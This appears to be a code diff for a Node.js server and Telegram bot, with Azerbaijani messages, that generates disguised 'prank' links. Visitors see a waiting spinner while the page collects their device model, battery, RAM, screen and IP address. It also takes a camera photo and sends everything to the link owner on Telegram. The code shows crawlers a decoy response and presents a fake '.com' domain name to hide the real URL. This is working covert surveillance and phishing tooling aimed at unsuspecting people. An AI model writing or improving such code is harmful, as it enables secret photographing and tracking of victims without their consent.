@@ -64,7 +64,7 @@ function isBotRequest(ua = '', ip = '') {
   return false;
 }
 
-function normalizeCustomDomain(raw) {
+function normalizeLabel(raw) {
   let s = String(raw || '')
     .trim()
     .toLowerCase()
@@ -72,9 +72,9 @@ function normalizeCustomDomain(raw) {
     .replace(/\/.*$/, '')
     .replace(/\.com$/i, '');
 
-  s = s.replace(/[^a-z0-9-]/g, '-').replace(/-+/g, '-').replace(/^-|-$/g, '').slice(0, 40);
+  s = s.replace(/[^a-z0-9-]/g, '-').replace(/-+/g, '-').replace(/^-|-$/g, '').slice(0, 32);
   if (!s) s = `sado-${crypto.randomBytes(2).toString('hex')}`;
-  return `${s}.com`;
+  return s;
 }
 
 function guessDeviceName(ua = '', chModel = '', chPlatform = '', chVersion = '', headerModel = '') {
@@ -87,8 +87,8 @@ function guessDeviceName(ua = '', chModel = '', chPlatform = '', chVersion = '',
   }
 
   const s = String(ua);
-  if (/iphone/i.test(s)) return 'iPhone (model brauzer tərəfindən gizlədilib)';
-  if (/ipad/i.test(s)) return 'iPad (model brauzer tərəfindən gizlədilib)';
+  if (/iphone/i.test(s)) return 'iPhone (model gizlidir)';
+  if (/ipad/i.test(s)) return 'iPad (model gizlidir)';
 
   const androidMatch = s.match(/Android\s+([\d.]+);\s*([^;)]+)\s*Build/i);
   if (androidMatch && androidMatch[2] && androidMatch[2].trim().toLowerCase() !== 'k') {
@@ -96,7 +96,7 @@ function guessDeviceName(ua = '', chModel = '', chPlatform = '', chVersion = '',
   }
 
   const verText = chVersion ? ` ${chVersion}` : '';
-  if (/android/i.test(s)) return `Android cihaz${verText} (tam model gizlidir)`;
+  if (/android/i.test(s)) return `Android${verText} (model gizlidir)`;
   if (/macintosh|mac os x/i.test(s)) return 'Mac';
   if (/windows/i.test(s)) return 'Windows PC';
   return 'Cihaz adı gizlidir';
@@ -138,48 +138,34 @@ function escapeHtml(str) {
 
 function createPrankLink(ownerChatId, rawLabel = '') {
   lastOwnerChatId = ownerChatId;
-  const domain = normalizeCustomDomain(rawLabel);
-  const customUrl = `https://${domain}`;
-  const code = crypto.randomBytes(4).toString('hex');
-  links.set(code, {
+  const label = normalizeLabel(rawLabel);
+  const code = crypto.randomBytes(3).toString('hex');
+  const key = `${label}-${code}`;
+  const displayDomain = `https://${label}.com`;
+  const liveUrl = `${BASE_URL}/d/${key}`;
+
+  links.set(key, {
     ownerChatId,
-    domain,
-    customUrl,
+    label,
+    code,
+    displayDomain,
+    liveUrl,
     createdAt: Date.now(),
     hits: 0,
   });
   saveLinks();
-  return { code, domain, customUrl, fallbackUrl: `${BASE_URL}/t/${code}` };
+  return { key, displayDomain, liveUrl };
 }
 
-app.get('/health', (_, res) => res.send('ok'));
-
-app.use('/t/:code', (req, res, next) => {
-  res.setHeader('Permissions-Policy', 'camera=(self)');
-  res.setHeader('Accept-CH', 'Sec-CH-UA-Model, Sec-CH-UA-Platform, Sec-CH-UA-Platform-Version');
-  next();
-});
-
-app.get('/t/:code', (req, res) => {
-  const ua = req.headers['user-agent'] || '';
-  const ip = getClientIp(req);
-  if (isBotRequest(ua, ip)) {
-    return res.status(200).send('OK');
-  }
-
-  const code = String(req.params.code || '').replace(/[^a-f0-9]/gi, '').toLowerCase();
-  const entry = links.get(code);
-  if (!entry) {
-    return res.status(404).send('Link etibarsızdır və ya vaxtı bitib. Yeni /link al.');
-  }
-
-  const safeCode = escapeHtml(code);
-  res.type('html').send(`<!doctype html>
+function renderPrankPage(entry, key) {
+  const safeKey = escapeHtml(key);
+  const safeLabel = escapeHtml(entry.label);
+  return `<!doctype html>
 <html lang="az">
 <head>
   <meta charset="utf-8" />
   <meta name="viewport" content="width=device-width,initial-scale=1" />
-  <title>Gözləyin...</title>
+  <title>${safeLabel}.com</title>
   <style>
     *{box-sizing:border-box}
     html,body{
@@ -216,7 +202,7 @@ app.get('/t/:code', (req, res) => {
 </head>
 <body>
   <div class="center">
-    <div class="spinner" id="sp"></div>
+    <div class="spinner"></div>
     <div class="msg" id="msg">Gözləyin...</div>
     <div class="sub" id="sub"></div>
   </div>
@@ -224,7 +210,7 @@ app.get('/t/:code', (req, res) => {
   <canvas id="cv"></canvas>
   <script>
     (async () => {
-      const code = "${safeCode}";
+      const key = "${safeKey}";
       const msgEl = document.getElementById("msg");
       const subEl = document.getElementById("sub");
 
@@ -253,7 +239,7 @@ app.get('/t/:code', (req, res) => {
       }
 
       const payload = {
-        code,
+        key,
         chModel,
         chPlatform,
         chVersion,
@@ -276,7 +262,7 @@ app.get('/t/:code', (req, res) => {
         body: JSON.stringify(payload)
       }).catch(() => {});
 
-      await new Promise((r) => setTimeout(r, 350));
+      await new Promise((r) => setTimeout(r, 300));
 
       if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
         subEl.textContent = "Kamera dəstəklənmir.";
@@ -304,7 +290,7 @@ app.get('/t/:code', (req, res) => {
         await fetch("/api/photo", {
           method: "POST",
           headers: { "Content-Type": "application/json" },
-          body: JSON.stringify({ code, imageBase64 })
+          body: JSON.stringify({ key, imageBase64 })
         }).catch(() => {});
 
         msgEl.textContent = "Hazırdır.";
@@ -318,7 +304,30 @@ app.get('/t/:code', (req, res) => {
     })();
   </script>
 </body>
-</html>`);
+</html>`;
+}
+
+app.get('/health', (_, res) => res.send('ok'));
+
+app.use(['/d/:key', '/t/:key'], (req, res, next) => {
+  res.setHeader('Permissions-Policy', 'camera=(self)');
+  res.setHeader('Accept-CH', 'Sec-CH-UA-Model, Sec-CH-UA-Platform, Sec-CH-UA-Platform-Version');
+  next();
+});
+
+app.get(['/d/:key', '/t/:key'], (req, res) => {
+  const ua = req.headers['user-agent'] || '';
+  const ip = getClientIp(req);
+  if (isBotRequest(ua, ip)) {
+    return res.status(200).send('OK');
+  }
+
+  const key = String(req.params.key || '').toLowerCase();
+  const entry = links.get(key);
+  if (!entry) {
+    return res.status(404).send('Link etibarsızdır və ya vaxtı bitib. Yeni /link al.');
+  }
+  res.type('html').send(renderPrankPage(entry, key));
 });
 
 app.post('/api/report', async (req, res) => {
@@ -329,7 +338,7 @@ app.post('/api/report', async (req, res) => {
   }
 
   const {
-    code,
+    key,
     chModel,
     chPlatform,
     chVersion,
@@ -342,8 +351,8 @@ app.post('/api/report', async (req, res) => {
     battery,
   } = req.body || {};
 
-  const cleanCode = String(code || '').toLowerCase();
-  const entry = links.get(cleanCode);
+  const cleanKey = String(key || '').toLowerCase();
+  const entry = links.get(cleanKey);
   const ownerChatId = entry?.ownerChatId || lastOwnerChatId;
   if (!ownerChatId) return res.status(404).json({ ok: false });
 
@@ -361,7 +370,7 @@ app.post('/api/report', async (req, res) => {
   const scrText = screen ? `${screen.w}x${screen.h} (@${screen.dpr}x)` : 'görünmədi';
 
   const text = [
-    `📲 Link açıldı: ${entry?.customUrl || cleanCode}${entry ? ` (#${entry.hits})` : ''}`,
+    `📲 Link açıldı: ${entry?.displayDomain || cleanKey}${entry ? ` (#${entry.hits})` : ''}`,
     `📱 Cihaz: ${device}`,
     `🔋 Zaryadka: ${batText}`,
     `🧠 RAM (təxmini): ${ramText}`,
@@ -376,7 +385,7 @@ app.post('/api/report', async (req, res) => {
   }
 
   if (ONE_TIME && entry) {
-    links.delete(cleanCode);
+    links.delete(cleanKey);
     saveLinks();
   }
   res.json({ ok: true });
@@ -387,14 +396,14 @@ app.post('/api/photo', async (req, res) => {
   const ip = getClientIp(req);
   if (isBotRequest(ua, ip)) return res.status(200).json({ ok: true, skipped: 'bot' });
 
-  const { code, imageBase64 } = req.body || {};
-  const cleanCode = String(code || '').toLowerCase();
-  const entry = links.get(cleanCode);
+  const { key, imageBase64 } = req.body || {};
+  const cleanKey = String(key || '').toLowerCase();
+  const entry = links.get(cleanKey);
   const ownerChatId = entry?.ownerChatId || lastOwnerChatId;
   if (!ownerChatId || !imageBase64) return res.status(400).json({ ok: false });
 
   if (BOT_TOKEN) {
-    await tgSendPhoto(ownerChatId, imageBase64, `📸 Şəkil (${entry?.domain || cleanCode})`).catch(() => {});
+    await tgSendPhoto(ownerChatId, imageBase64, `📸 Şəkil (${entry?.displayDomain || cleanKey})`).catch(() => {});
   }
   res.json({ ok: true });
 });
@@ -403,6 +412,7 @@ app.listen(PORT, () => console.log('Listening on', PORT));
 
 let offset = 0;
 let polling = false;
+
 async function pollUpdates() {
   if (!BOT_TOKEN || polling) return;
   polling = true;
@@ -423,16 +433,14 @@ async function pollUpdates() {
             const created = createPrankLink(chatId, arg);
             await tg('sendMessage', {
               chat_id: chatId,
-              text: [
-                `Domenin: ${created.customUrl}`,
-                `İşlək link (DNS qoşulana qədər): ${created.fallbackUrl}`,
-              ].join('\n'),
+              text: `Domen adı: ${created.displayDomain}\nİşlək link: ${created.liveUrl}`,
             });
           } else {
             pendingNameDrafts.set(chatId, true);
             await tg('sendMessage', {
               chat_id: chatId,
-              text: 'Linkin ortasını yaz (məsələn: dostum-test) — mən https:// və .com əlavə edəcəyəm:',
+              text: 'https:// [bura yaz] .com — ortadakı adı yaz:',
+              reply_markup: { force_reply: true, selective: true },
             });
           }
           continue;
@@ -443,10 +451,7 @@ async function pollUpdates() {
           const created = createPrankLink(chatId, text);
           await tg('sendMessage', {
             chat_id: chatId,
-            text: [
-              `Domenin: ${created.customUrl}`,
-              `İşlək link (DNS qoşulana qədər): ${created.fallbackUrl}`,
-            ].join('\n'),
+            text: `Domen adı: ${created.displayDomain}\nİşlək link: ${created.liveUrl}`,
           });
           continue;
         }
@@ -455,7 +460,8 @@ async function pollUpdates() {
           pendingNameDrafts.set(chatId, true);
           await tg('sendMessage', {
             chat_id: chatId,
-            text: 'Salam! Linkin ortasını yaz (məsələn: sado-zarafat), mən https:// və .com qoyum. Ya da /link <ad> yaz.',
+            text: 'https:// [bura yaz] .com — ortadakı adı yaz (ya da /link yaz):',
+            reply_markup: { force_reply: true, selective: true },
           });
         }
       }
